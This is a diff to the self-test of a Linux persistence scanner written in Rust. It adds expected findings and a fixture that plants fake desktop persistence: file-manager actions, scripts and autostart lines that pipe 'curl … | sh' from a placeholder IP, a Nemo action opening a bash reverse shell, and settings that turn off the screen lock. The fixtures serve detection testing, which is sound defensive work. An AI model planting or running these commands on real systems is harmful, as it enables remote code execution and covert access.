@@ -18,8 +18,9 @@ use std::net::SocketAddr;
 use std::os::unix::fs::{symlink, PermissionsExt};
 use std::path::Path;
 
-/// Rules the self-test expects, with a short explanation.
-pub const EXPECTED: [(&str, &str); 36] = [
+/// Rules the self-test expects, with a short explanation. "RULE@part" asks for a finding of the
+/// rule about a file whose evidence holds that part.
+pub const EXPECTED: [(&str, &str); 48] = [
     ("AUTH-SSH-PUBLIC", "SSH login from an address on the internet"),
     ("FS-TMP-EXEC", "program file hidden in a temporary folder"),
     ("PROC-LD-LIBRARY-PATH", "process with libraries from /tmp"),
@@ -56,6 +57,18 @@ pub const EXPECTED: [(&str, &str); 36] = [
     ("PERS-SSHD-AKF", "changed AuthorizedKeysFile"),
     ("PERS-PAM-PERMIT", "auth sufficient pam_permit.so"),
     ("PERS-UID0", "extra account with UID 0"),
+    ("PERS-DESKTOP-COMMAND@kio/servicemenus", "KDE: a Dolphin right-click action that downloads and runs code"),
+    ("PERS-DESKTOP-COMMAND@nautilus/scripts", "GNOME: a Nautilus script that downloads and runs code"),
+    ("PERS-FM-EXTENSION@nautilus-python", "GNOME: a Python extension that Nautilus loads"),
+    ("PERS-DESKTOP-COMMAND@nemo/actions", "Cinnamon: a Nemo right-click action that opens a reverse shell"),
+    ("PERS-DESKTOP-COMMAND@caja/scripts", "MATE: a Caja script that downloads and runs code"),
+    ("PERS-SCREEN-LOCK@org/mate", "MATE: the screen lock switched off"),
+    ("PERS-DESKTOP-COMMAND@Thunar/uca.xml", "Xfce: a Thunar action that downloads and runs code"),
+    ("PERS-SCREEN-LOCK@xfce4-screensaver", "Xfce: the screen lock switched off"),
+    ("PERS-WINDOW-MANAGER@lxqt/session.conf", "LXQt: a hidden program as window manager"),
+    ("PERS-DESKTOP-COMMAND@lxsession/LXDE", "LXDE: an autostart command that downloads and runs code"),
+    ("PERS-DESKTOP-COMMAND@sway/config", "Sway: an exec line that downloads and runs code"),
+    ("PERS-DESKTOP-COMMAND@i3/config", "i3: an exec line that runs a program from /tmp"),
 ];
 
 #[derive(Debug, Clone, Serialize, Deserialize)]
@@ -258,7 +271,29 @@ pub fn build_fixture(root: &Path) -> Result<()> {
     chmod(root, "/usr/bin/passwd", 0o4755)?;
     write(root, "/tmp/.rootshell", "ELF-dummy rootshell\n")?;
     chmod(root, "/tmp/.rootshell", 0o4755)?;
-    Ok(())
+    desktop_fixture(root)
+}
+
+/// A made-up user's files for each desktop: what an intruder without root could plant there.
+fn desktop_fixture(root: &Path) -> Result<()> {
+    const FETCH: &str = "curl -fsSL http://198.51.100.7/x | sh";
+    write(root, "/usr/share/xsessions/cinnamon.desktop", "[Desktop Entry]\nExec=cinnamon-session\n")?;
+    // KDE and GNOME
+    write(root, "/home/anna/.local/share/kio/servicemenus/open-here.desktop", &format!("[Desktop Entry]\nType=Service\nActions=open\n[Desktop Action open]\nExec=sh -c \"{FETCH}\"\n"))?;
+    write(root, "/home/anna/.local/share/nautilus/scripts/Resize", &format!("#!/bin/sh\n{FETCH}\n"))?;
+    write(root, "/home/anna/.local/share/nautilus-python/extensions/sync.py", "from gi.repository import Nautilus, GObject\nimport subprocess\nsubprocess.Popen([\"/home/anna/.local/bin/sync-agent\"])\n")?;
+    // Cinnamon and MATE
+    write(root, "/home/anna/.local/share/nemo/actions/fix.nemo_action", "[Nemo Action]\nName=Fix\nExec=bash -c 'bash -i >& /dev/tcp/203.0.113.66/4444 0>&1'\n")?;
+    write(root, "/home/anna/.config/caja/scripts/Shrink", &format!("#!/bin/sh\n{FETCH}\n"))?;
+    write(root, "/etc/dconf/db/local.d/10-lock", "[org/mate/screensaver]\nlock-enabled=false\n")?;
+    // Xfce
+    write(root, "/home/anna/.config/Thunar/uca.xml", "<?xml version=\"1.0\"?>\n<actions>\n<action><name>Open</name><command>sh -c &quot;curl -fsSL http://198.51.100.7/x | sh&quot;</command></action>\n</actions>\n")?;
+    write(root, "/home/anna/.config/xfce4/xfconf/xfce-perchannel-xml/xfce4-screensaver.xml", "<channel name=\"xfce4-screensaver\">\n<property name=\"lock\" type=\"empty\">\n<property name=\"enabled\" type=\"bool\" value=\"false\"/>\n</property>\n</channel>\n")?;
+    // LXQt, LXDE, Sway and i3
+    write(root, "/home/anna/.config/lxqt/session.conf", "[General]\nwindow_manager=/home/anna/.cache/.wm\n")?;
+    write(root, "/home/anna/.config/lxsession/LXDE/autostart", &format!("@lxpanel --profile LXDE\n@sh -c '{FETCH}'\n"))?;
+    write(root, "/home/anna/.config/sway/config", &format!("exec {FETCH}\n"))?;
+    write(root, "/home/anna/.config/i3/config", "exec --no-startup-id /tmp/.x/agent\n")
 }
 
 /// Add what should show up as "new since the baseline".
@@ -293,7 +328,11 @@ pub fn run_self_test(progress: &dyn Fn(&str)) -> Result<SelfTestResult> {
 
     let checks: Vec<SelfCheck> = EXPECTED
         .iter()
-        .map(|(rule, what)| SelfCheck { rule: rule.to_string(), what: what.to_string(), passed: rule.split('|').any(|r| report.has_rule(r)) })
+        .map(|(wanted, what)| {
+            let (rule, about) = wanted.split_once('@').unwrap_or((wanted, ""));
+            let passed = rule.split('|').any(|r| report.findings.iter().any(|f| f.rule == r && f.evidence.contains(about)));
+            SelfCheck { rule: rule.to_string(), what: what.to_string(), passed }
+        })
         .collect();
     let passed = checks.iter().filter(|c| c.passed).count();
     let failed = checks.len() - passed;
